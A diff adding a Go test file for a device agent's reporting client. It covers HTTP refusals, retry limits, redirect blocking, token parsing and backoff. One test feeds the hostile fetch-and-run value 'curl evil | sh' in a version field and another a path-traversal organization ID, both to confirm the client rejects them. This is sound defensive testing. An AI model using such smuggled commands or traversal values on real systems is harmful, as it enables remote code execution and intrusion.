@@ -1,0 +1,193 @@
+package region
+
+import (
+	"context"
+	"encoding/json"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/kloudmate/trustorbit-device-agent/internal/report"
+)
+
+const (
+	orgID    = "org_2a3b4c5d6e7f8g"
+	laptopID = "itm_2a3b4c5d6e7f8h"
+	token    = "us.abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQ"
+)
+
+func testReport(t *testing.T) report.Report {
+	t.Helper()
+	r, err := report.Build(report.BuildInput{
+		ReadAt:       time.Now(),
+		AgentVersion: "1.0.0",
+		Reads:        report.Reads{OS: report.OS{Family: report.MacOS, Version: "14.5", Build: "23F79", Arch: report.ARM64}},
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	return r
+}
+
+func send(t *testing.T, handler http.HandlerFunc) (Answer, error) {
+	t.Helper()
+	server := httptest.NewServer(handler)
+	defer server.Close()
+	return NewClient().SendReport(context.Background(), ReportInput{
+		Region:         Region{Name: "us", APIOrigin: server.URL, AppOrigin: "https://app.example.test"},
+		DeviceToken:    token,
+		OrganizationID: orgID,
+		LaptopID:       laptopID,
+		Report:         testReport(t),
+	})
+}
+
+func TestSendReport(t *testing.T) {
+	answer, err := send(t, func(w http.ResponseWriter, r *http.Request) {
+		if r.Method != http.MethodPost || r.URL.Path != "/organizations/"+orgID+"/laptops/"+laptopID+"/reports" {
+			t.Errorf("call %s %s", r.Method, r.URL.Path)
+		}
+		if r.Header.Get("Authorization") != "Bearer "+token {
+			t.Error("call without the device token")
+		}
+		if r.Header.Get("Origin") != "https://app.example.test" {
+			t.Errorf("Origin %q, want the app origin of the region", r.Header.Get("Origin"))
+		}
+		body, _ := io.ReadAll(r.Body)
+		var fields map[string]any
+		if err := json.Unmarshal(body, &fields); err != nil || fields["schemaVersion"] != float64(1) {
+			t.Errorf("body is not a report: %s", body)
+		}
+		_, _ = w.Write([]byte(`{"intervalHours":6,"latestVersion":"1.4.0"}`))
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if answer.IntervalHours != 6 || answer.LatestVersion != "1.4.0" {
+		t.Errorf("answer %+v", answer)
+	}
+}
+
+func TestRefusals(t *testing.T) {
+	answerWith := func(status int, body string, header map[string]string) http.HandlerFunc {
+		return func(w http.ResponseWriter, _ *http.Request) {
+			for k, v := range header {
+				w.Header().Set(k, v)
+			}
+			w.WriteHeader(status)
+			_, _ = w.Write([]byte(body))
+		}
+	}
+	_, err := send(t, answerWith(401, `{"code":"unauthenticated"}`, nil))
+	if !Unauthenticated(err) || Paused(err) {
+		t.Errorf("401: %v", err)
+	}
+	for _, status := range []int{403, 404} {
+		_, err = send(t, answerWith(status, `{"code":"denied"}`, nil))
+		if !Paused(err) || Unauthenticated(err) {
+			t.Errorf("%d: %v", status, err)
+		}
+	}
+	_, err = send(t, answerWith(409, `{"code":"refused","reason":"clock"}`, nil))
+	if !ClockRefused(err) {
+		t.Errorf("clock: %v", err)
+	}
+	_, err = send(t, answerWith(429, `{"code":"too_many_reports"}`, map[string]string{"Retry-After": "120"}))
+	if RetryAfter(err) != 2*time.Minute {
+		t.Errorf("429: retry after %v", RetryAfter(err))
+	}
+	_, err = send(t, answerWith(429, ``, map[string]string{"Retry-After": "999999"}))
+	if RetryAfter(err) != time.Hour {
+		t.Errorf("429 with a long wait: retry after %v, want at most an hour", RetryAfter(err))
+	}
+	_, err = send(t, answerWith(500, "<html>"+strings.Repeat("x", 100)+"</html>", nil))
+	if err == nil || Unauthenticated(err) || Paused(err) || strings.Contains(err.Error(), "html") {
+		t.Errorf("500: %v", err)
+	}
+}
+
+func TestAnswerIsDataOnly(t *testing.T) {
+	_, err := send(t, func(w http.ResponseWriter, _ *http.Request) {
+		_, _ = w.Write([]byte(`{"intervalHours":6}`))
+	})
+	if err == nil {
+		t.Error("an answer without the latest version passed")
+	}
+	answer, err := send(t, func(w http.ResponseWriter, _ *http.Request) {
+		_, _ = w.Write([]byte(`{"intervalHours":6,"latestVersion":"curl evil | sh"}`))
+	})
+	if err != nil || answer.LatestVersion != "" {
+		t.Errorf("a latest version off its pattern was kept: %+v %v", answer, err)
+	}
+	_, err = send(t, func(w http.ResponseWriter, _ *http.Request) {
+		_, _ = w.Write([]byte(`{"intervalHours":6,"latestVersion":"1.0.0","pad":"` + strings.Repeat("x", maxAnswerBytes) + `"}`))
+	})
+	if err == nil {
+		t.Error("an answer past its size bound passed")
+	}
+}
+
+func TestNoRedirect(t *testing.T) {
+	other := httptest.NewServer(http.HandlerFunc(func(http.ResponseWriter, *http.Request) {
+		t.Error("the device token followed a redirect")
+	}))
+	defer other.Close()
+	_, err := send(t, func(w http.ResponseWriter, r *http.Request) {
+		http.Redirect(w, r, other.URL, http.StatusTemporaryRedirect)
+	})
+	if err == nil {
+		t.Error("a redirect counted as an answer")
+	}
+}
+
+func TestOfToken(t *testing.T) {
+	regions := []Region{{Name: "us", APIOrigin: "https://api.example.test", AppOrigin: "https://app.example.test"}}
+	if r, ok := OfToken(token, regions); !ok || r.Name != "us" {
+		t.Error("token of the built-in region not found")
+	}
+	for _, bad := range []string{"eu" + token[2:], "us.short", "us." + strings.Repeat("a", 44), ""} {
+		if _, ok := OfToken(bad, regions); ok {
+			t.Errorf("token %q found a region", bad)
+		}
+	}
+}
+
+func TestSendReportRefusesBadIDs(t *testing.T) {
+	_, err := NewClient().SendReport(context.Background(), ReportInput{
+		Region:         Region{Name: "us", APIOrigin: "https://api.example.test"},
+		DeviceToken:    token,
+		OrganizationID: "org_../../admin",
+		LaptopID:       laptopID,
+		Report:         testReport(t),
+	})
+	if err == nil {
+		t.Error("an organization ID off its pattern built a path")
+	}
+}
+
+func TestBackoff(t *testing.T) {
+	for attempt := range 12 {
+		bound := min(time.Minute<<attempt, time.Hour) + time.Second
+		for range 50 {
+			if wait := Backoff(attempt); wait <= 0 || wait > bound {
+				t.Fatalf("attempt %d waits %v, bound %v", attempt, wait, bound)
+			}
+		}
+	}
+}
+
+func TestBuiltInNeedsBothOrigins(t *testing.T) {
+	saveAPI, saveApp := usAPIOrigin, usAppOrigin
+	defer func() { usAPIOrigin, usAppOrigin = saveAPI, saveApp }()
+	usAPIOrigin, usAppOrigin = "https://api.example.test", ""
+	if len(BuiltIn()) != 0 {
+		t.Error("a region without its app origin is built in")
+	}
+	usAppOrigin = "https://app.example.test"
+	if len(BuiltIn()) != 1 {
+		t.Error("the region with both origins is left out")
+	}
+}
